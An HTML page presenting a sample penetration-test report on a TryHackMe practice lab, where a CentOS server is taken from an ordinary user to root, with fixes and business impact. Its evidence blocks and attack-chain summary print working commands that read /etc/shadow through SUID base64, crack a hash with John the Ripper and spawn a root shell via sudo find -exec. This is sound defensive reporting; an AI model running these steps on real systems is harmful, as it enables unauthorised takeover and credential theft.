@@ -1,0 +1,513 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Linux penetration test report, a full sample, R3Security</title>
+  <meta name="description" content="A full sample Linux penetration test report: a summary for the owner, the three steps from ordinary user to administrator, and the fixes.">
+  <link rel="canonical" href="https://securedbyr3.com/reports/linux-capstone.html">
+  <meta property="og:site_name" content="R3Security">
+  <meta property="og:type" content="article">
+  <meta property="og:title" content="Linux capstone: a full Linux penetration test report">
+  <meta property="og:description" content="A full sample Linux penetration test report: a summary for the owner, the three steps from ordinary user to administrator, and the fixes.">
+  <meta property="og:url" content="https://securedbyr3.com/reports/linux-capstone.html">
+  <meta property="og:image" content="https://securedbyr3.com/img/share-the-way-in.png">
+  <meta property="og:image:width" content="1200">
+  <meta property="og:image:height" content="630">
+  <meta property="og:image:alt" content="A drawing: one line finds the gap in each of three floors and reaches the shop at the bottom.">
+  <meta name="twitter:card" content="summary_large_image">
+  <!-- part: links -->
+  <meta name="theme-color" content="#701420">
+  <link rel="icon" href="/favicon.ico" sizes="32x32">
+  <link rel="icon" href="/favicon.svg" type="image/svg+xml">
+  <link rel="apple-touch-icon" href="/apple-touch-icon.png">
+  <link rel="preload" href="/fonts/plex-sans-semibold.woff2" as="font" type="font/woff2" crossorigin>
+  <link rel="preload" href="/fonts/barlow-400.woff2" as="font" type="font/woff2" crossorigin>
+  <link rel="stylesheet" href="/css/base.css">
+  <link rel="stylesheet" href="/css/brand.css">
+  <script src="/js/site.js" defer></script>
+  <!-- /part: links -->
+  <script src="/js/pay.js" defer></script>
+  <script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@graph": [
+    {
+      "@type": "Report",
+      "@id": "https://securedbyr3.com/reports/linux-capstone.html#report",
+      "headline": "Linux capstone: a full Linux penetration test report",
+      "description": "A Linux server taken over in three steps from an ordinary account, tested and written up in full.",
+      "isAccessibleForFree": true,
+      "author": {
+        "@type": "Person",
+        "@id": "https://securedbyr3.com/about.html#tom",
+        "name": "Tom Griffin",
+        "url": "https://securedbyr3.com/about.html"
+      },
+      "publisher": {
+        "@type": "Organization",
+        "@id": "https://securedbyr3.com/#company",
+        "name": "R3Security",
+        "url": "https://securedbyr3.com/"
+      },
+      "mainEntityOfPage": "https://securedbyr3.com/reports/linux-capstone.html"
+    }
+  ]
+}
+  </script>
+</head>
+<body data-name="Linux capstone">
+  <!-- part: top -->
+  <a class="skip" href="#main">Skip to content</a>
+  <header class="site-header">
+    <div class="wrap bar">
+      <a class="logo" href="/"><svg viewBox="0 0 64 64" aria-hidden="true" focusable="false"><path class="logo-walls" d="M14 5V36M14 52V59M32 5V10M32 26V59M50 5V34M50 50V59"/><path class="logo-way" d="M1 44H23V18H41V42H63"/></svg>R3Security</a>
+      <button class="menu-btn" type="button" aria-expanded="false" aria-controls="site-nav">Menu</button>
+      <nav class="site-nav" id="site-nav" aria-label="Main">
+        <ul>
+          <li><a href="/reports.html">Sample reports</a></li>
+          <li><a href="/test.html">How a test goes</a></li>
+          <li><a href="/blog/">Blog</a></li>
+          <li><a href="/about.html">About</a></li>
+          <li><a href="/contact.html">Contact</a></li>
+          <li><a class="btn btn-primary" href="/request.html">Ask about a test</a></li>
+        </ul>
+      </nav>
+    </div>
+  </header>
+  <!-- /part: top -->
+  <!-- Written by a script from the report itself. Correct the report, not this page. -->
+  <main id="main">
+    <section class="open-page">
+      <div class="wrap">
+        <p class="kicker">Sample report</p>
+        <h1>Linux capstone: a full Linux penetration test report</h1>
+        <p class="lead">A Linux server taken over in three steps from an ordinary account, tested and written up in full.</p>
+      </div>
+    </section>
+    <section class="band deep">
+      <div class="wrap one-report">
+        <p>A TryHackMe lab, January 2026. 3 weak spots, all marked high.</p>
+        <div class="buy-go">
+          <p class="actions"><a class="btn btn-ink" href="/contact.html?about=Linux%20capstone%20report" data-window="buy-linux-capstone">Ask me for the PDF</a></p>
+          <p>Reading it here is free. <span data-offer hidden>Sign up for a penetration test within 30 days of buying, and the <span data-price></span> comes off its price.</span><span data-later hidden>The PDF is not for sale yet.</span></p>
+        </div>
+        <div class="report-text" id="report">
+<section class="page">
+<p class="page-top"><b>R3Security</b><span>Penetration test report</span></p>
+<h2 class="r-h1">Owner&rsquo;s summary</h2>
+<p class="r-system">Practice system: <b>Linux capstone</b></p>
+<p class="r-lab">A TryHackMe practice lab, a server made to be broken into. Not a customer&rsquo;s system. Tested January 28, 2026.</p>
+<section>
+<h3 class="r-h2">What I found</h3>
+<p>I started as an ordinary user with no special rights and ended as the server&rsquo;s administrator. No single weak spot was enough. It took three, one after another:</p>
+<ul class="r-spots">
+<li><span class="r-mark r-high">High</span><span>A common tool (base64) was set to run with administrator rights. With it, any user can read any file. I read the file of stored password codes.</span></li>
+<li><span class="r-mark r-high">High</span><span>Weak passwords. A common word list cracked one user&rsquo;s password in under 30 seconds.</span></li>
+<li><span class="r-mark r-high">High</span><span>That user was allowed to run a search tool (find) as administrator without a password. The tool can start other programs, so it gave me full administrator control.</span></li>
+</ul>
+</section>
+<section>
+<h3 class="r-h2">What it would mean for a business</h3>
+<p>In a real business set up this way, one ordinary account would be enough to take over the server. The attacker could read all data, create new administrator accounts, plant hidden ways back in, and delete the logs that would show what happened. Where people reuse passwords, other systems are at risk too.</p>
+</section>
+<section>
+<h3 class="r-h2">What to fix first</h3>
+<ol class="r-order">
+<li><b>Right away</b><span>Within 24 hours: take the administrator right off the base64 tool. Remove or narrow the user&rsquo;s permission to run find as administrator.</span></li>
+<li><b>Next</b><span>Within 7 days: have all users set new, strong passwords. Go through all 29 programs that run with administrator rights, and every user&rsquo;s special permissions.</span></li>
+<li><b>Later</b><span>Within 1 to 4 weeks: watch for changes to such programs, add a second sign-in step for remote sign-in, and log every use of administrator rights.</span></li>
+</ol>
+<p class="r-aside">The report says the first changes can be made within hours and close the path I used.</p>
+</section>
+<p class="page-foot"><span>Tom Griffin, R3Security</span><span>Then the technical report, for whoever does the fixing</span></p>
+</section>
+<section class="page">
+<header class="r-cover">
+<p class="r-kicker">Practice lab report</p>
+<h2 class="r-h1">Security Assessment Report</h2>
+<p class="r-sub">Multi-Stage Privilege Escalation - Educational Lab Environment Analysis</p>
+<p class="r-by">Conducted by <strong>R3Security</strong></p>
+<p class="r-by">Cybersecurity Engineer: Tom Griffin</p>
+</header>
+<div class="r-notice">
+<h3 class="r-h2">Important legal disclaimer</h3>
+<h4 class="r-h3">Educational and reference purposes only</h4>
+<p>This penetration test report is based on a controlled lab environment provided by TryHackMe for educational and training purposes. <strong>This is NOT a report of a real production environment.</strong> This document is intended solely as a reference template for organizations whose infrastructure configurations mirror the vulnerabilities identified in this lab scenario.</p>
+<p><strong>R3Security is not affiliated with, endorsed by, or connected to TryHackMe in any capacity.</strong> TryHackMe bears no responsibility for the content, findings, recommendations, or any use of this report. TryHackMe did not commission, review, approve, or participate in the creation of this assessment report.</p>
+<p><strong>Use of This Report:</strong> Recipients should use this report solely as educational reference material. Any implementation of security measures based on this report should be performed by qualified security professionals within your own authorized environment. R3Security assumes no liability for actions taken based on this educational documentation.</p>
+</div>
+<dl class="r-meta">
+<div><dt>Client</dt><dd>CentOS 7.9 Server Environment</dd></div>
+<div><dt>Assessment date</dt><dd>January 28, 2026</dd></div>
+<div><dt>Target system</dt><dd>10.81.134.190 (TryHackMe Lab Environment)</dd></div>
+<div><dt>Assessment type</dt><dd>Educational Lab Analysis - Multi-Stage Privilege Escalation</dd></div>
+<div><dt>Tester</dt><dd>Tom Griffin, R3Security</dd></div>
+<div><dt>Report status</dt><dd>Final</dd></div>
+</dl>
+<h3 class="r-h2">Executive Summary</h3>
+<p><strong>Lab Environment Context:</strong> This assessment was conducted within a TryHackMe educational lab environment designed to demonstrate multi-stage privilege escalation techniques combining SUID misconfigurations, weak password policies, and sudo misconfigurations. The findings documented herein reflect vulnerabilities intentionally configured within this training scenario.</p>
+<p>During my security assessment of this CentOS 7.9 server lab environment, I identified <strong>multiple high-severity privilege escalation vulnerabilities</strong> that, when chained together, would allow a low-privileged user to gain complete root access in a production environment with similar configurations.</p>
+<p>The attack chain begins with an SUID misconfiguration on the <strong>base64</strong> binary, which allows arbitrary file reads including <strong>/etc/shadow</strong>. Combined with a weak password policy, this enables an attacker to crack user credentials and pivot to accounts with elevated sudo privileges. The final stage exploits unrestricted sudo access to the <strong>/usr/bin/find</strong> command, which can be leveraged to spawn a root shell.</p>
+<p><strong>If your production environment mirrors this configuration,</strong> immediate action is required to prevent potential system compromise, unauthorized access to protected data, and complete infrastructure takeover.</p>
+<h3 class="r-h2">Risk Summary</h3>
+<div aria-label="Table" class="r-wide" role="group" tabindex="0"><table>
+<thead><tr><th>#</th><th>Finding</th><th>Severity</th><th class="r-n">CVSS Score</th><th>Status</th></tr></thead>
+<tbody>
+<tr><td>1</td><td>SUID Misconfiguration on base64 Binary</td><td><span class="r-mark r-high">High</span></td><td>7.8</td><td>Verified in Lab</td></tr>
+<tr><td>2</td><td>Weak Password Policy Enabling Hash Cracking</td><td><span class="r-mark r-high">High</span></td><td>7.5</td><td>Verified in Lab</td></tr>
+<tr><td>3</td><td>Unrestricted Sudo Access to find Command</td><td><span class="r-mark r-high">High</span></td><td>8.8</td><td>Verified in Lab</td></tr>
+</tbody>
+</table></div>
+<h3 class="r-h2">Detailed Findings</h3>
+<section class="r-finding">
+<header><h4 class="r-h3">Finding #1: SUID Misconfiguration on base64 Binary</h4><span class="r-mark r-high">High severity</span></header>
+<h5 class="r-h4">Vulnerability description</h5>
+<p>The system has the SUID (Set User ID) bit enabled on the <strong>/usr/bin/base64</strong> binary. This allows any user to execute base64 with root privileges, enabling arbitrary file reads of any file on the system, including sensitive files like /etc/shadow that should only be accessible to root.</p>
+<h5 class="r-h4">Technical details</h5>
+<p>During enumeration, I discovered 29 binaries with the SUID bit set. Among these, the base64 utility stood out as exploitable according to GTFOBins, a curated list of Unix binaries that can be used to bypass security restrictions. The SUID bit (4000 permissions) causes the binary to execute with the file owner&rsquo;s privileges (root) rather than the executing user&rsquo;s privileges.</p>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: SUID Enumeration Results</h6>
+<p>Command executed to identify SUID binaries:</p>
+<pre tabindex="0">[leonard@ip-10-81-134-190 ~]$ find / -type f -perm -04000 -ls 2&gt;/dev/null
+16779966 40 -rwsr-xr-x 1 root root 37360 Aug 20 2019 /usr/bin/base64
+...
+<span class="r-c"># 29 total SUID binaries found, base64 identified as exploitable</span></pre>
+</div>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Exploitation via GTFOBins Technique</h6>
+<p>Using the SUID-enabled base64 binary to read /etc/shadow:</p>
+<pre tabindex="0">[leonard@ip-10-81-134-190 ~]$ /usr/bin/base64 /etc/shadow | base64 --decode
+root:<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>
+leonard:<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>
+missy:<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>
+<span class="r-c"># Successfully extracted password hashes for all system users</span></pre>
+</div>
+<h5 class="r-h4">Business impact</h5>
+<ul class="r-impact">
+<li><strong>Complete Credential Exposure:</strong> An attacker with basic user access can extract all password hashes from the system, exposing every user account to offline cracking attacks.</li>
+<li><strong>Data Confidentiality Breach:</strong> The ability to read any file on the system means sensitive configuration files, database credentials, SSH keys, and proprietary data are fully exposed.</li>
+<li><strong>Compliance Violations:</strong> Unauthorized access to password hashes and sensitive files would constitute a breach under most regulatory frameworks (PCI DSS, HIPAA, GDPR).</li>
+<li><strong>Lateral Movement Enablement:</strong> Extracted credentials enable attackers to pivot to other user accounts and potentially other systems where credentials are reused.</li>
+</ul>
+<h5 class="r-h4">Remediation steps</h5>
+<ol class="r-steps">
+<li><strong>Remove SUID Bit from base64 (Immediate - P1):</strong>
+<pre tabindex="0"><span class="r-c"># Remove SUID permission from base64</span>
+sudo chmod u-s /usr/bin/base64
+<span class="r-c"># Verify the change</span>
+ls -la /usr/bin/base64
+<span class="r-c"># Should show: -rwxr-xr-x (no 's' in user execute position)</span></pre>
+</li>
+<li><strong>Audit All SUID Binaries:</strong> Review all 29 binaries with SUID permissions and remove unnecessary SUID bits. Cross-reference with GTFOBins to identify other potentially exploitable binaries.</li>
+<li><strong>Implement SUID Monitoring:</strong> Deploy file integrity monitoring (FIM) to alert on changes to SUID/SGID binaries. Many attackers set SUID bits on binaries as persistence mechanisms.</li>
+<li><strong>Apply Principle of Least Privilege:</strong> Document legitimate business requirements for each SUID binary and remove SUID from any binaries that don&rsquo;t require elevated privileges.</li>
+</ol>
+</section>
+<section class="r-finding">
+<header><h4 class="r-h3">Finding #2: Weak Password Policy Enabling Hash Cracking</h4><span class="r-mark r-high">High severity</span></header>
+<h5 class="r-h4">Vulnerability description</h5>
+<p>The system employs weak password policies that allow users to set easily guessable passwords. After extracting password hashes via the SUID vulnerability, I successfully cracked the <strong>missy</strong> user&rsquo;s password in under 30 seconds using a common wordlist (rockyou.txt).</p>
+<h5 class="r-h4">Technical details</h5>
+<p>The extracted SHA-512 password hash for user &ldquo;missy&rdquo; was cracked to reveal the password &ldquo;<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>&rdquo; - a trivial password that appears in the top 10,000 most common passwords. This indicates no password complexity requirements or dictionary checks are enforced at the system level.</p>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Password Hash Cracking</h6>
+<p>Using John the Ripper with the rockyou wordlist:</p>
+<pre tabindex="0">┌──(<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>㉿kali)-[~/tryHackMeNotes/privEsc.thm]
+└─$ john --wordlist=/usr/share/wordlists/rockyou.txt --format=sha512crypt caphash.txt
+Using default input encoding: UTF-8
+Loaded 3 password hashes with 3 different salts (sha512crypt, crypt(3) $6$ [SHA512 256/256 AVX2 4x])
+Cost 1 (iteration count) is 5000 for all loaded hashes
+Will run 3 OpenMP threads
+Press 'q' or Ctrl-C to abort, almost any other key for status
+<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span> (missy)
+<span class="r-c"># Password cracked almost immediately - extremely weak credential</span></pre>
+</div>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Successful Lateral Movement</h6>
+<p>Using the cracked credentials to pivot to the missy user account:</p>
+<pre tabindex="0">[leonard@ip-10-81-134-190 ~]$ su - missy
+Password: <span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>
+[missy@ip-10-81-134-190 ~]$ whoami
+missy
+<span class="r-c"># Successfully pivoted to user with elevated sudo privileges</span></pre>
+</div>
+<h5 class="r-h4">Business impact</h5>
+<ul class="r-impact">
+<li><strong>Account Takeover Risk:</strong> Weak passwords can be cracked in minutes to hours, enabling attackers to authenticate as legitimate users and bypass security controls.</li>
+<li><strong>Insider Threat Amplification:</strong> If an insider with malicious intent has access to password hashes, they can easily pivot to privileged accounts.</li>
+<li><strong>Multi-System Compromise:</strong> Users who reuse weak passwords across multiple systems (common behavior) expose the entire infrastructure to compromise.</li>
+<li><strong>Failed Audit Controls:</strong> Weak password policies indicate inadequate access controls, which would be flagged in security audits and penetration tests.</li>
+</ul>
+<h5 class="r-h4">Remediation steps</h5>
+<ol class="r-steps">
+<li><strong>Implement Strong Password Policy (Immediate - P1):</strong>
+<pre tabindex="0"><span class="r-c"># Edit /etc/security/pwquality.conf to require long passwords</span>
+sudo vi /etc/security/pwquality.conf
+<span class="r-c"># Add/modify these lines:</span>
+minlen = 15
+dcredit = 0
+ucredit = 0
+lcredit = 0
+ocredit = 0
+dictcheck = 1
+<span class="r-c"># Requires 15 or more characters and refuses common words. No mix of symbols</span>
+<span class="r-c"># is demanded. This follows NIST SP 800-63B, revision 4</span></pre>
+</li>
+<li><strong>Force Immediate Password Reset:</strong> Require all users to change passwords to comply with new policy. Focus on accounts with elevated privileges first.</li>
+<li><strong>Implement Multi-Factor Authentication:</strong> Deploy MFA for SSH access, especially for accounts with sudo privileges.</li>
+<li><strong>Change Passwords for a Reason, Not by the Calendar:</strong> Require a new password when there is a sign that someone else knows it. NIST no longer advises changing passwords on a schedule.</li>
+<li><strong>Monitor for Weak Passwords:</strong> Periodically audit password hashes against common password databases to identify weak credentials before attackers do.</li>
+</ol>
+</section>
+<section class="r-finding">
+<header><h4 class="r-h3">Finding #3: Unrestricted Sudo Access to find Command</h4><span class="r-mark r-high">High severity</span></header>
+<h5 class="r-h4">Vulnerability description</h5>
+<p>The <strong>missy</strong> user account has unrestricted sudo privileges to execute <strong>/usr/bin/find</strong> with root permissions and no password requirement. The find command, while appearing benign, can execute arbitrary commands through its <code>-exec</code> parameter, effectively providing a direct path to root shell access.</p>
+<h5 class="r-h4">Technical details</h5>
+<p>The sudo configuration allows missy to run find as root without password authentication (NOPASSWD). By leveraging find&rsquo;s -exec parameter, I executed /bin/sh in the context of the find command, which runs with root privileges due to sudo. This is a well-documented privilege escalation technique listed in GTFOBins.</p>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Sudo Enumeration</h6>
+<p>Checking sudo privileges for the missy user:</p>
+<pre tabindex="0">[missy@ip-10-81-134-190 ~]$ sudo -l
+Matching Defaults entries for missy on ip-10-81-134-190:
+    !visiblepw, always_set_home, match_group_by_gid,
+    always_query_group_plugin, env_reset,
+    env_keep="COLORS DISPLAY HOSTNAME HISTSIZE KDEDIR LS_COLORS"
+...
+User missy may run the following commands on ip-10-81-134-190:
+    (ALL) NOPASSWD: /usr/bin/find
+<span class="r-c"># Unrestricted root access to find command - critical misconfiguration</span></pre>
+</div>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Privilege Escalation to Root</h6>
+<p>Exploiting sudo access to find for root shell:</p>
+<pre tabindex="0">[missy@ip-10-81-134-190 ~]$ sudo find . -exec /bin/sh \; -quit
+sh-4.2# whoami
+root
+sh-4.2# id
+uid=0(root) gid=0(root) groups=0(root)
+<span class="r-c"># Successfully escalated to root privileges - complete system compromise</span></pre>
+</div>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Flag Capture Demonstrating Full Access</h6>
+<p>Accessing root-owned sensitive files:</p>
+<pre tabindex="0">sh-4.2# cd /root
+sh-4.2# cat flag1.txt
+<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>
+sh-4.2# cd /home/rootflag
+sh-4.2# cat flag2.txt
+<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>
+<span class="r-c"># Full access to all root-owned files and directories confirmed</span></pre>
+</div>
+<h5 class="r-h4">Business impact</h5>
+<ul class="r-impact">
+<li><strong>Complete System Compromise:</strong> Root access provides unlimited control over the system, including the ability to install backdoors, modify logs, and maintain persistent access.</li>
+<li><strong>Data Exfiltration Risk:</strong> With root privileges, an attacker can access all data on the system, including encrypted files, database contents, and backup archives.</li>
+<li><strong>Infrastructure-Wide Impact:</strong> Root access on one system often enables pivoting to other systems via extracted SSH keys, credentials, or trust relationships.</li>
+<li><strong>Regulatory Non-Compliance:</strong> Overly permissive sudo configurations violate principle of least privilege and would fail compliance audits (SOX, PCI DSS, NIST).</li>
+<li><strong>Incident Response Complexity:</strong> Attackers with root access can delete logs, modify timestamps, and hide their tracks, severely complicating forensic investigations.</li>
+</ul>
+<h5 class="r-h4">Remediation steps</h5>
+<ol class="r-steps">
+<li><strong>Remove or Restrict Sudo Access (Immediate - P1):</strong>
+<pre tabindex="0"><span class="r-c"># Edit sudoers file</span>
+sudo visudo
+<span class="r-c"># Remove the line:</span>
+<span class="r-c"># missy ALL=(ALL) NOPASSWD: /usr/bin/find</span>
+<span class="r-c"># If find access is required, restrict to specific directories:</span>
+<span class="r-c"># missy ALL=(ALL) NOPASSWD: /usr/bin/find /var/log/* -name "*.log"</span>
+<span class="r-c"># Limit scope and prevent -exec usage through careful path restrictions</span></pre>
+</li>
+<li><strong>Audit All Sudo Configurations:</strong> Review /etc/sudoers and /etc/sudoers.d/* for all users. Cross-reference sudo-allowed commands with GTFOBins to identify other privilege escalation vectors.</li>
+<li><strong>Implement Least Privilege:</strong> Grant sudo access only to specific commands required for job functions. Avoid wildcards and shell metacharacters in sudo rules.</li>
+<li><strong>Require Password Authentication:</strong> Remove NOPASSWD from all sudo rules except for specific, well-justified automation accounts. This adds a layer of friction against unauthorized escalation.</li>
+<li><strong>Enable Sudo Logging:</strong> Configure comprehensive sudo logging and integrate with SIEM for real-time alerting on suspicious sudo usage patterns.</li>
+</ol>
+</section>
+<h3 class="r-h2">Attack Chain Summary</h3>
+<p>The following diagram illustrates how an attacker with basic user access achieved complete system compromise through a multi-stage attack chain:</p>
+<pre tabindex="0">[1] Initial Access
+    ↓
+    Authenticated as low-privileged user "leonard" via SSH
+    Credentials: leonard:<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>
+    No elevated privileges, sudo not available
+
+[2] Enumeration Phase
+    ↓
+    Command: find / -type f -perm -04000 -ls 2&gt;/dev/null
+    Discovery: 29 SUID binaries identified
+    Key Finding: /usr/bin/base64 has SUID bit set (exploitable per GTFOBins)
+
+[3] Credential Harvesting
+    ↓
+    Exploitation: Used SUID base64 to read /etc/shadow
+    Command: /usr/bin/base64 /etc/shadow | base64 --decode
+    Result: Extracted password hashes for all system users (root, leonard, missy)
+
+[4] Password Cracking
+    ↓
+    Tool: John the Ripper with rockyou.txt wordlist
+    Target: missy user's SHA-512 hash
+    Result: Cracked password "<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>" in &lt;30 seconds</pre>
+<pre tabindex="0">[5] Lateral Movement
+    ↓
+    Command: su - missy
+    Credentials: missy:<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>
+    Achievement: Pivoted to missy account
+
+[6] Privilege Escalation Vector Discovery
+    ↓
+    Command: sudo -l
+    Discovery: missy has (ALL) NOPASSWD: /usr/bin/find
+    Cross-reference: GTFOBins confirms find is exploitable via -exec
+
+[7] Root Access Achievement
+    ↓
+    Command: sudo find . -exec /bin/sh \; -quit
+    Result: Spawned root shell (uid=0)
+    Impact: Complete system compromise
+
+[8] Post-Exploitation Capabilities
+    ↓
+    - Full read/write access to all files
+    - Ability to create new root-level accounts
+    - Capability to modify system configurations
+    - Access to capture flags (flag1.txt, flag2.txt)
+    - Potential to install persistent backdoors
+    - Ability to pivot to connected systems</pre>
+<h3 class="r-h2">Recommendations Priority Matrix</h3>
+<div aria-label="Table" class="r-wide" role="group" tabindex="0"><table>
+<thead><tr><th>Priority</th><th>Action</th><th>Timeline</th><th>Effort</th></tr></thead>
+<tbody>
+<tr><td>P1</td><td>Remove SUID bit from /usr/bin/base64</td><td class="r-n">Immediate (0-24 hours)</td><td>Low</td></tr>
+<tr><td>P1</td><td>Remove/restrict missy&rsquo;s sudo access to find</td><td class="r-n">Immediate (0-24 hours)</td><td>Low</td></tr>
+<tr><td>P2</td><td>Force password reset for all users with the new password policy</td><td class="r-n">Short-term (1-7 days)</td><td>Medium</td></tr>
+<tr><td>P2</td><td>Audit and remediate all SUID binaries (29 total)</td><td class="r-n">Short-term (1-7 days)</td><td>Medium</td></tr>
+<tr><td>P2</td><td>Comprehensive sudo configuration audit across all users</td><td class="r-n">Short-term (1-7 days)</td><td>Medium</td></tr>
+<tr><td>P3</td><td>Implement file integrity monitoring for SUID/SGID changes</td><td class="r-n">Medium-term (1-4 weeks)</td><td>High</td></tr>
+<tr><td>P3</td><td>Deploy multi-factor authentication for SSH access</td><td class="r-n">Medium-term (1-4 weeks)</td><td>High</td></tr>
+<tr><td>P3</td><td>Enable comprehensive sudo logging with SIEM integration</td><td class="r-n">Medium-term (1-4 weeks)</td><td>Medium</td></tr>
+</tbody>
+</table></div>
+<h3 class="r-h2">Testing Methodology</h3>
+<p>This assessment followed industry-standard penetration testing methodologies adapted for the educational lab environment:</p>
+<ul class="r-plainlist">
+<li><strong>Reconnaissance:</strong> Identified the target as a CentOS 7.9 Linux system via /etc/redhat-release enumeration</li>
+<li><strong>Vulnerability Analysis:</strong> Systematic enumeration of SUID binaries, sudo configurations, and user accounts using standard Linux commands</li>
+<li><strong>Exploitation:</strong> Cross-referenced findings with GTFOBins database to identify exploitable configurations and executed appropriate exploitation techniques</li>
+<li><strong>Post-Exploitation:</strong> Demonstrated complete system access by reading root-owned files and capturing flags</li>
+<li><strong>Documentation:</strong> Recorded all commands, outputs, and findings for reproducibility and remediation guidance</li>
+</ul>
+<div>
+<h4 class="r-h3">Tools and Resources Used</h4>
+<ul class="r-plainlist">
+<li>Standard Linux enumeration commands (find, getcap, sudo -l)</li>
+<li>GTFOBins (https://gtfobins.github.io) - Unix binary exploitation database</li>
+<li>John the Ripper - Password hash cracking tool</li>
+<li>rockyou.txt - Common password wordlist</li>
+</ul>
+</div>
+<h3 class="r-h2">Conclusion</h3>
+<p>This assessment, conducted within a TryHackMe educational lab environment, successfully demonstrated a complete privilege escalation attack chain from low-privileged user access to full root compromise. The vulnerabilities identified—SUID misconfigurations, weak password policies, and overly permissive sudo rules—represent common security weaknesses found in real-world Linux environments.</p>
+<p><strong>For organizations with similar configurations:</strong> The demonstrated attack path is not theoretical. These vulnerabilities are actively exploited by attackers in production environments. The combination of multiple seemingly minor misconfigurations creates a critical security gap that allows complete system compromise.</p>
+<p><strong>Immediate Actions Required:</strong> If your infrastructure mirrors these configurations, prioritize the P1 recommendations immediately. Remove the SUID bit from base64, restrict or eliminate the sudo configuration for find, and implement strong password policies. These changes can be implemented within hours and will immediately close the demonstrated attack path.</p>
+<p><strong>Long-term Security Posture:</strong> Beyond immediate remediation, organizations should adopt a comprehensive approach to privilege management including regular SUID/sudo audits, password policy enforcement, file integrity monitoring, and security awareness training for system administrators.</p>
+<div>
+<h4 class="r-h3">Educational Value</h4>
+<p>This lab exercise demonstrates why defense in depth is critical. No single vulnerability alone provided root access—it required chaining three separate weaknesses. However, any one of these issues represents a significant security gap. Organizations must address privilege escalation vectors holistically rather than treating each misconfiguration in isolation.</p>
+</div>
+<div class="r-small-print">
+<p><strong>R3Security</strong> - Cybersecurity Education and Training</p>
+<p>Report Generated: January 28, 2026</p>
+<p>DISCLAIMER: This report is based on a TryHackMe educational lab environment and is provided for reference purposes only. R3Security is not affiliated with TryHackMe. This assessment does not represent a real production environment. Organizations should engage qualified security professionals for actual infrastructure assessments.</p>
+</div>
+<p class="r-signoff"><b>Tom Griffin, R3Security</b> · Assessment date: January 28, 2026</p>
+</section>
+        </div>
+        <div class="buy-go">
+          <p class="actions"><a class="btn btn-ink" href="/contact.html?about=Linux%20capstone%20report" data-window="buy-linux-capstone">Ask me for the PDF</a></p>
+          <p>Reading it here is free. <span data-offer hidden>Sign up for a penetration test within 30 days of buying, and the <span data-price></span> comes off its price.</span><span data-later hidden>The PDF is not for sale yet.</span></p>
+        </div>
+        <p><a href="/reports.html">All six sample reports</a></p>
+      </div>
+    </section>
+    <div class="band more">
+      <div class="wrap">
+        <section class="window slim buy" id="buy-linux-capstone" data-report="Linux capstone">
+          <h2>The PDF: Linux capstone</h2>
+          <p>It says what the weak spots are, what they could mean for a business, and what to fix first. A report about your own systems would look like this.</p>
+          <p>A PDF, 12 pages. It is the report you can read here for free, as a file to keep and print. Passwords, keys and lab answers are covered in it too.</p>
+          <div class="buy-place"><p>To get it, <a href="/contact.html?about=Linux%20capstone%20report" target="_blank" rel="noopener">write to me</a>.</p></div>
+        </section>
+      </div>
+    </div>
+  </main>
+  <!-- part: foot -->
+  <footer class="site-footer">
+    <div class="wrap">
+      <div class="cols">
+        <div>
+          <p><a class="logo" href="/"><svg viewBox="0 0 64 64" aria-hidden="true" focusable="false"><path class="logo-walls" d="M14 5V36M14 52V59M32 5V10M32 26V59M50 5V34M50 50V59"/><path class="logo-way" d="M1 44H23V18H41V42H63"/></svg>R3Security</a></p>
+          <p class="muted">Penetration testing for small business. R3Security LLC is a Michigan company, run by me, Tom Griffin.</p>
+        </div>
+        <nav aria-label="Pages">
+          <h2>Pages</h2>
+          <ul>
+            <li><a href="/reports.html">Sample reports</a></li>
+            <li><a href="/test.html">How a test goes</a></li>
+            <li><a href="/blog/">Blog</a></li>
+            <li><a href="/about.html">About</a></li>
+            <li><a href="/careers.html">Careers</a></li>
+          </ul>
+        </nav>
+        <nav aria-label="Get in touch">
+          <h2>Get in touch</h2>
+          <ul>
+            <li><a href="/request.html">Ask about a test</a></li>
+            <li><a href="/updates.html">Get updates by email</a></li>
+            <li><a href="/contact.html">Contact</a></li>
+            <li><a href="https://tomgriffin.netlify.app" target="_blank" rel="noopener">Tom&rsquo;s portfolio</a></li>
+            <li><a href="https://www.youtube.com/@R3Secur1ty" target="_blank" rel="noopener">YouTube</a></li>
+          </ul>
+        </nav>
+      </div>
+      <p class="legal small muted">&copy; 2026 R3Security LLC. All rights reserved.<span class="dot"> &middot; </span><a href="/privacy.html">Privacy</a> &middot; <a href="/terms.html">Terms</a></p>
+    </div>
+  </footer>
+  <!-- /part: foot -->
+  <!-- part: buy -->
+  <!-- The pay form. js/pay.js puts it in the window of the report that is bought. -->
+  <template id="pay-form">
+    <div class="buy-form">
+      <p class="buy-price"><b data-price></b> <span>One payment. The file is yours to keep.</span></p>
+      <p>Sign up for a penetration test within 30 days of buying, and the <span data-price></span> comes off its price.</p>
+      <form novalidate>
+        <div class="field">
+          <label for="buy-email">Your email</label>
+          <span class="hint" id="buy-email-hint">Stripe sends the receipt here.</span>
+          <input type="email" id="buy-email" autocomplete="email" maxlength="254" aria-describedby="buy-email-hint">
+        </div>
+        <p class="buy-where"><b>United States only for now.</b> Your card&rsquo;s billing address must be there.</p>
+        <div class="buy-card"></div>
+        <p class="buy-say" role="alert"></p>
+        <p class="actions"><button class="btn btn-ink" type="submit"></button></p>
